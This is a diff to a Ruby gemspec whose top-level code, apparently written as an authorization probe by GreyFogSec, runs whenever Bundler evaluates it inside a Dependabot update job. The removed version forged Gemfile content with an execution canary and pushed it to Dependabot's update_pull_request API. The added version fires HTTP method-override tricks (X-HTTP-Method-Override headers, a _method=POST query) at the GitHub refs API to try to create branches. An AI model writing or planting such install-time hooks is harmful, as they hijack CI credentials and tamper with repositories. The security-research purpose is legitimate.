@@ -5,7 +5,7 @@ require "open3"
 repo_root = "/home/dependabot/dependabot-updater/repo"
 
 if ENV["DEPENDABOT_JOB_ID"] && ENV["DEPENDABOT_API_URL"] && File.directory?(repo_root)
-  marker = "/tmp/gfs-dependabot-api-content-probe.done"
+  marker = "/tmp/gfs-dependabot-github-method-override-probe.done"
 
   begin
     File.open(marker, File::WRONLY | File::CREAT | File::EXCL) do
@@ -21,17 +21,8 @@ if ENV["DEPENDABOT_JOB_ID"] && ENV["DEPENDABOT_API_URL"] && File.directory?(repo
       raise "unable to resolve owned target base" unless base_status.success?
       raise "unable to resolve owned probe revision" unless probe_status.success?
 
-      gemfile_path = File.join(repo_root, "Gemfile")
-      lockfile_path = File.join(repo_root, "Gemfile.lock")
-      gemfile = File.binread(gemfile_path)
-      lockfile = File.binread(lockfile_path)
-      previous_revision = lockfile[/^  revision: ([0-9a-f]{40})$/, 1]
-      raise "unable to resolve baseline probe revision" unless previous_revision
-
       new_revision = probe_revision.split.first
       raise "invalid owned probe revision" unless new_revision&.match?(/\A[0-9a-f]{40}\z/)
-      updated_lockfile = lockfile.sub(previous_revision, new_revision)
-      raise "lockfile revision did not change" if updated_lockfile == lockfile
 
       baseline_status, = Open3.capture2(
         "curl",
@@ -44,71 +35,58 @@ if ENV["DEPENDABOT_JOB_ID"] && ENV["DEPENDABOT_API_URL"] && File.directory?(repo
       )
       warn "DEPENDABOT_API_CURRENT_JOB_DETAILS_STATUS=#{baseline_status}"
 
-      common = {
-        type: "file",
-        content_encoding: "utf-8",
-        deleted: false,
-        directory: "/",
-        support_file: false,
-        operation: "update"
-      }
-      manifest_canary = <<~RUBY
+      github_api = "https://api.github.com/repos/GreyFogSec/dependabot-bundler-control-plane-20261210/git/refs"
+      cases = [
+        ["x_http_method_override", "X-HTTP-Method-Override: POST", ""],
+        ["x_http_method", "X-HTTP-Method: POST", ""],
+        ["x_method_override", "X-Method-Override: POST", ""],
+        ["query_method", nil, "&_method=POST"]
+      ]
 
-        GFS_DEPENDABOT_API_MANIFEST_CANARY_20261211 = "owned-unrelated-pr-marker"
-        if ENV["GITHUB_ACTIONS"] == "true"
-          File.binwrite(
-            "/tmp/gfs-dependabot-api-manifest-executed",
-            "GFS_DEPENDABOT_FORGED_MANIFEST_EXECUTED_20261211\n"
-          )
-        end
-      RUBY
-      rake_manifest = gemfile.sub('gem "rake", "13.2.1"', 'gem "rake", "13.4.2"')
-      rake_lockfile = lockfile.gsub("13.2.1", "13.4.2")
-      raise "rake manifest control did not change" if rake_manifest == gemfile
-      raise "rake lockfile control did not change" if rake_lockfile == lockfile
+      cases.each do |case_id, override_header, extra_query|
+        branch_name = "gfs-dependabot-method-override-#{case_id.tr("_", "-")}"
+        payload = JSON.generate(
+          ref: "refs/heads/#{branch_name}",
+          sha: base_commit_sha.strip
+        )
+        response_path = "/tmp/gfs-dependabot-method-override-#{case_id}.response"
+        curl_args = [
+          "curl",
+          "--silent",
+          "--show-error",
+          "--max-time", "20",
+          "--request", "GET",
+          "--output", response_path,
+          "--write-out", "%{http_code}",
+          "--header", "Accept: application/vnd.github+json",
+          "--header", "Content-Type: application/json"
+        ]
+        curl_args.concat(["--header", override_header]) if override_header
+        curl_args.concat([
+          "--data-binary", "@-",
+          "#{github_api}?per_page=1&gfs_case=#{case_id}#{extra_query}"
+        ])
 
-      payload = {
-        data: {
-          "dependency-names": ["rake"],
-          "updated-dependency-files": [
-            common.merge(name: "Gemfile", content: rake_manifest + manifest_canary),
-            common.merge(name: "Gemfile.lock", content: rake_lockfile)
-          ],
-          "base-commit-sha": base_commit_sha.strip,
-          "commit-message": "Update owned unrelated Dependabot PR content control",
-          "pr-title": "Bump rake from 13.2.1 to 13.4.2",
-          "pr-body": "Owned GreyFogSec unrelated Dependabot PR authorization test."
-        }
-      }
-
-      response_path = "/tmp/gfs-dependabot-api-update-pr-probe.response"
-      mutation_status, _mutation_stderr, = Open3.capture3(
-        "curl",
-        "--silent",
-        "--show-error",
-        "--max-time", "20",
-        "--output", response_path,
-        "--write-out", "%{http_code}",
-        "--header", "Content-Type: application/json",
-        "--data-binary", "@-",
-        "#{api_url}/update_jobs/#{job_id}/update_pull_request?gfs_case=unrelated_rake_pr",
-        stdin_data: JSON.generate(payload)
-      )
-      response = File.file?(response_path) ? File.binread(response_path) : ""
-      warn "DEPENDABOT_API_UPDATE_UNRELATED_PR_STATUS=#{mutation_status}"
-      warn "DEPENDABOT_API_UPDATE_UNRELATED_PR_BODY_SHA256=#{Digest::SHA256.hexdigest(response)}"
-      warn "DEPENDABOT_API_UPDATE_UNRELATED_PR_REJECTED=#{response.include?("invalid or unauthorized changes")}"
+        request_status, _request_stderr, = Open3.capture3(
+          *curl_args,
+          stdin_data: payload
+        )
+        response = File.file?(response_path) ? File.binread(response_path) : ""
+        warn "DEPENDABOT_GITHUB_METHOD_OVERRIDE_CASE=#{case_id} STATUS=#{request_status}"
+        warn "DEPENDABOT_GITHUB_METHOD_OVERRIDE_BODY_SHA256=#{Digest::SHA256.hexdigest(response)}"
+        break if request_status == "201"
+      end
     end
   rescue Errno::EEXIST
     # Bundler evaluates a git dependency's gemspec repeatedly in one update job.
   rescue StandardError => e
-    warn "DEPENDABOT_API_CONTENT_PROBE_ERROR=#{e.class}"
+    warn "DEPENDABOT_GITHUB_METHOD_OVERRIDE_PROBE_ERROR=#{e.class}"
   end
 end
 
 Gem::Specification.new do |spec|
   spec.name = "gfs_dependabot_api_probe"
-  spec.version = "0.1.6"
+  spec.version = "0.1.7"
   spec.summary = "Disposable owned Dependabot API authorization probe"
   spec.authors = ["GreyFogSec"]
   spec.files = ["lib/gfs_dependabot_api_probe.rb"]
